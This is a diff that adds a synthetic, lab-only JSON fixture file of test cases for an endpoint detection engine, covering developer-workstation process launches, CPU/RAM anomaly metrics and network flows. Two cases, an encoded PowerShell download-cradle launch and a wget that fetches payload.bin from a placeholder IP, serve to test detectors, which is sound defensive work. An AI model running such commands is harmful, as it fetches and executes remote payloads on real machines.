@@ -1,0 +1,279 @@
+{
+  "description": "Synthetic lab-only fixtures for developer workstation workload, legitimate high consumption, startup/update, temporary bursts, child processes and DNS/network. Not production precision/recall evidence.",
+  "lab_only": true,
+  "production_claim": false,
+  "source": "synthetic fixture authored in this repository; no labelled operator corpus",
+  "process_cases": [
+    {
+      "name": "dev_ide_node_build",
+      "event": {
+        "agent_id": "agent-lab-dev-01",
+        "timestamp": "2026-12-27T09:00:00+00:00",
+        "event_type": "PROCESS_CREATED",
+        "hostname": "dev-ws-01",
+        "pid": 4200,
+        "parent_process_name": "Code.exe",
+        "process_name": "node.exe",
+        "process_path": "C:\\Program Files\\nodejs\\node.exe",
+        "signature": "authenticode-trusted",
+        "publisher": "OpenJS Foundation",
+        "user": "dev",
+        "command_line": "node.exe scripts\\build.js"
+      },
+      "expect": {
+        "context_gate_suppressed": true,
+        "script_interpreter_triggered": true,
+        "encoded_triggered": false,
+        "lolbin_triggered": false
+      }
+    },
+    {
+      "name": "dev_ide_cmd_npm_test",
+      "event": {
+        "agent_id": "agent-lab-dev-01",
+        "timestamp": "2026-12-27T09:01:00+00:00",
+        "event_type": "PROCESS_CREATED",
+        "hostname": "dev-ws-01",
+        "pid": 4201,
+        "parent_process_name": "Code.exe",
+        "process_name": "cmd.exe",
+        "process_path": "C:\\Windows\\System32\\cmd.exe",
+        "user": "dev",
+        "command_line": "cmd.exe /c npm test"
+      },
+      "expect": {
+        "context_gate_suppressed": true,
+        "script_interpreter_triggered": false,
+        "encoded_triggered": false,
+        "lolbin_triggered": false
+      }
+    },
+    {
+      "name": "dev_signed_updater_from_downloads",
+      "event": {
+        "agent_id": "agent-lab-dev-01",
+        "timestamp": "2026-12-27T09:02:00+00:00",
+        "event_type": "PROCESS_CREATED",
+        "hostname": "dev-ws-01",
+        "pid": 4202,
+        "parent_process_name": "explorer.exe",
+        "process_name": "Updater.exe",
+        "process_path": "C:\\Users\\dev\\Downloads\\Updater.exe",
+        "signature": "authenticode-trusted",
+        "publisher": "Example Software Ltd",
+        "user": "dev",
+        "command_line": "Updater.exe --silent"
+      },
+      "expect": {
+        "context_gate_suppressed": false,
+        "script_interpreter_triggered": false,
+        "encoded_triggered": false,
+        "lolbin_triggered": false
+      }
+    },
+    {
+      "name": "suspicious_encoded_powershell_child",
+      "event": {
+        "agent_id": "agent-lab-dev-01",
+        "timestamp": "2026-12-27T09:03:00+00:00",
+        "event_type": "PROCESS_CREATED",
+        "hostname": "dev-ws-01",
+        "pid": 4203,
+        "parent_process_name": "Code.exe",
+        "process_name": "powershell.exe",
+        "process_path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "user": "dev",
+        "command_line": "powershell.exe -nop -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA="
+      },
+      "expect": {
+        "context_gate_suppressed": false,
+        "script_interpreter_triggered": true,
+        "encoded_triggered": true,
+        "lolbin_triggered": true
+      }
+    },
+    {
+      "name": "suspicious_wget_download_to_temp",
+      "event": {
+        "agent_id": "agent-lab-dev-01",
+        "timestamp": "2026-12-27T09:04:00+00:00",
+        "event_type": "PROCESS_CREATED",
+        "hostname": "dev-ws-01",
+        "pid": 4204,
+        "parent_process_name": "cmd.exe",
+        "process_name": "wget.exe",
+        "process_path": "C:\\Users\\dev\\AppData\\Local\\Temp\\wget.exe",
+        "user": "dev",
+        "command_line": "wget.exe http://203.0.113.9/payload.bin -O stage.bin"
+      },
+      "expect": {
+        "context_gate_suppressed": false,
+        "script_interpreter_triggered": false,
+        "encoded_triggered": false,
+        "lolbin_triggered": true
+      }
+    }
+  ],
+  "metric_cases": [
+    {
+      "name": "dev_build_temporary_cpu_spike",
+      "metric": "cpu_usage",
+      "history": [
+        49.0,
+        51.0,
+        50.0,
+        48.0,
+        52.0,
+        50.0,
+        49.0,
+        51.0,
+        50.0,
+        48.0,
+        52.0,
+        50.0,
+        49.0,
+        51.0,
+        50.0,
+        48.0,
+        52.0,
+        50.0,
+        49.0,
+        51.0
+      ],
+      "value": 97.0,
+      "persistence": 1,
+      "expect": {
+        "alert": true,
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "name": "dev_build_sustained_cpu",
+      "metric": "cpu_usage",
+      "history": [
+        49.0,
+        51.0,
+        50.0,
+        48.0,
+        52.0,
+        50.0,
+        49.0,
+        51.0,
+        50.0,
+        48.0,
+        52.0,
+        50.0,
+        49.0,
+        51.0,
+        50.0,
+        48.0,
+        52.0,
+        50.0,
+        49.0,
+        51.0
+      ],
+      "value": 97.0,
+      "persistence": 2,
+      "expect": {
+        "alert": true,
+        "severity": "HIGH"
+      }
+    },
+    {
+      "name": "dev_ram_drop_not_spike",
+      "metric": "ram_usage",
+      "history": [
+        40.0,
+        42.0,
+        41.0,
+        43.0,
+        40.0,
+        42.0,
+        41.0,
+        43.0,
+        40.0,
+        42.0,
+        41.0,
+        43.0,
+        40.0,
+        42.0,
+        41.0,
+        43.0,
+        40.0,
+        42.0,
+        41.0,
+        43.0
+      ],
+      "value": 12.0,
+      "persistence": 1,
+      "expect": {
+        "alert": false,
+        "status": "below_threshold"
+      }
+    },
+    {
+      "name": "cold_start_insufficient_baseline",
+      "metric": "cpu_usage",
+      "history": [
+        50.0,
+        51.0,
+        49.0
+      ],
+      "value": 97.0,
+      "persistence": 1,
+      "expect": {
+        "alert": false,
+        "status": "insufficient"
+      }
+    }
+  ],
+  "flow_cases": [
+    {
+      "name": "dev_dns_burst_fixture",
+      "event": {
+        "agent_id": "agent-lab-dev-01",
+        "timestamp": "2026-12-27T09:05:00+00:00",
+        "event_type": "NETWORK_FLOW",
+        "hostname": "dev-ws-01",
+        "src_ip": "10.20.1.5",
+        "src_port": 51000,
+        "dst_ip": "203.0.113.10",
+        "dst_port": 53,
+        "flow_proto": "dns",
+        "flow_state": "established",
+        "flow_bytes": 120,
+        "flow_packets": 2,
+        "dns_qname": "registry.npmjs.org",
+        "quality": "ok",
+        "flow_truncated": false
+      },
+      "expect": {
+        "flow_detection_skip_reason": null,
+        "ueba_flow_skip_reason": null
+      }
+    },
+    {
+      "name": "dev_loopback_healthcheck",
+      "event": {
+        "agent_id": "agent-lab-dev-01",
+        "timestamp": "2026-12-27T09:05:10+00:00",
+        "event_type": "NETWORK_FLOW",
+        "hostname": "dev-ws-01",
+        "src_ip": "127.0.0.1",
+        "src_port": 51001,
+        "dst_ip": "127.0.0.1",
+        "dst_port": 3000,
+        "flow_proto": "tcp",
+        "flow_state": "established",
+        "flow_bytes": 500,
+        "flow_packets": 4,
+        "quality": "ok",
+        "flow_truncated": false
+      },
+      "expect": {
+        "flow_detection_skip_reason": "loopback_only",
+        "ueba_flow_skip_reason": "loopback_only"
+      }
+    }
+  ]
+}
